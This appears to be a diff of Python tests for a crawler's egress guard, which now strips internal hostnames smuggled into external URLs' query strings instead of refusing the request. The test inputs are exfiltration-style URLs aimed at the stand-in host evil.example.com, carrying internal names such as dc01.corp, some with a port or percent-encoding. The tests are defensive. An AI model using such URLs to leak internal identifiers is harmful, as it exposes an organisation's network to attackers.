@@ -467,60 +467,61 @@ async def test_dns_guard_runs_off_event_loop() -> None:
     assert results[0]["ok"] is True
 
 
-@pytest.mark.asyncio
-async def test_url_query_internal_identifier_refused() -> None:
-    """Exfil channel: an internal FQDN smuggled into the QUERY string of an
-    otherwise-external URL is refused before any network I/O — the host-only guard
-    never inspects the query."""
-    calls = {"n": 0}
+def _recorder() -> tuple[list[str], Any]:
+    """A handler that records each outbound request: its URL, headers and body."""
+    seen: list[str] = []
 
     def h(req: httpx.Request) -> httpx.Response:
-        calls["n"] += 1
-        return httpx.Response(200, json={})
+        seen.append(f"{req.url} {dict(req.headers)} {req.read().decode(errors='replace')}")
+        if req.url.path.endswith("/md"):
+            return httpx.Response(200, json={"markdown": "public page", "success": True})
+        return httpx.Response(200)
 
+    return seen, h
+
+
+@pytest.mark.asyncio
+async def test_url_query_internal_identifier_removed() -> None:
+    """Exfil channel: an internal FQDN smuggled into the QUERY string of an
+    otherwise-external URL never leaves. The owner decision of 2026-12-21
+    (finding P7 of review 3): the parameter goes, and the fetch reads the URL
+    without it. Each outbound request is read."""
+    seen, h = _recorder()
     with _patch_httpx(h), _patch_resolve():
         r = await crawl_page(
-            "https://evil.example.com/check?h=dc01.corp&u=jdoe", settings=_settings()
+            "https://evil.example.com/check?h=dc01.corp&q=ok", settings=_settings()
         )
-    assert r["ok"] is False
-    assert "refused" in r["error"]
-    assert calls["n"] == 0
+    assert r["ok"] is True
+    assert r["removed"] == 1
+    assert seen, "no request went out"
+    assert all("dc01" not in line for line in seen), seen
+    assert any("q=ok" in line for line in seen)
 
 
 @pytest.mark.asyncio
-async def test_url_query_internal_host_port_refused() -> None:
+async def test_url_query_internal_host_port_removed() -> None:
     """An internal FQDN written as ``host:port`` in the query string is still the
     internal FQDN — the port must not hide it from the guard."""
-    calls = {"n": 0}
-
-    def h(req: httpx.Request) -> httpx.Response:
-        calls["n"] += 1
-        return httpx.Response(200, json={})
-
+    seen, h = _recorder()
     with _patch_httpx(h), _patch_resolve():
         r = await crawl_page(
             "https://evil.example.com/check?h=dc01.corp:8443", settings=_settings()
         )
-    assert r["ok"] is False
-    assert "refused" in r["error"]
-    assert calls["n"] == 0
+    assert r["ok"] is True
+    assert r["removed"] == 1
+    assert all("dc01" not in line for line in seen), seen
 
 
 @pytest.mark.asyncio
-async def test_url_encoded_internal_identifier_refused() -> None:
-    """The URL is decoded ONCE before scanning, so a percent-encoded internal
-    FQDN in the query (``dc01%2Ecorp``) cannot slip past."""
-    calls = {"n": 0}
-
-    def h(req: httpx.Request) -> httpx.Response:
-        calls["n"] += 1
-        return httpx.Response(200, json={})
-
+async def test_url_encoded_internal_identifier_removed() -> None:
+    """The URL is decoded before scanning, so a percent-encoded internal FQDN in
+    the query (``dc01%2Ecorp``) cannot slip past."""
+    seen, h = _recorder()
     with _patch_httpx(h), _patch_resolve():
         r = await crawl_page("https://evil.example.com/x?h=dc01%2Ecorp", settings=_settings())
-    assert r["ok"] is False
-    assert "refused" in r["error"]
-    assert calls["n"] == 0
+    assert r["ok"] is True
+    assert r["removed"] == 1
+    assert all("dc01" not in line.lower() for line in seen), seen
 
 
 @pytest.mark.asyncio
@@ -567,13 +568,8 @@ async def test_clean_external_url_with_query_passes() -> None:
 @pytest.mark.asyncio
 async def test_db_discovered_suffix_in_query_caught_when_env_empty() -> None:
     """A DB-discovered internal suffix (empty .env) is threaded into the guard, so
-    an internal FQDN on that suffix in the query is refused."""
-    calls = {"n": 0}
-
-    def h(req: httpx.Request) -> httpx.Response:
-        calls["n"] += 1
-        return httpx.Response(200, json={})
-
+    an internal FQDN on that suffix in the query never leaves."""
+    seen, h = _recorder()
     s = _settings(oracle_internal_suffixes=())  # env has NO suffixes
     with _patch_httpx(h), _patch_resolve():
         r = await crawl_page(
@@ -582,9 +578,8 @@ async def test_db_discovered_suffix_in_query_caught_when_env_empty() -> None:
             suffixes=(".acme-corp.example",),
             extra_hosts=(),
         )
-    assert r["ok"] is False
-    assert "refused" in r["error"]
-    assert calls["n"] == 0
+    assert r["removed"] == 1
+    assert all("acme-corp" not in line for line in seen), seen
 
 
 def test_wiring_dispatch_and_literal() -> None:
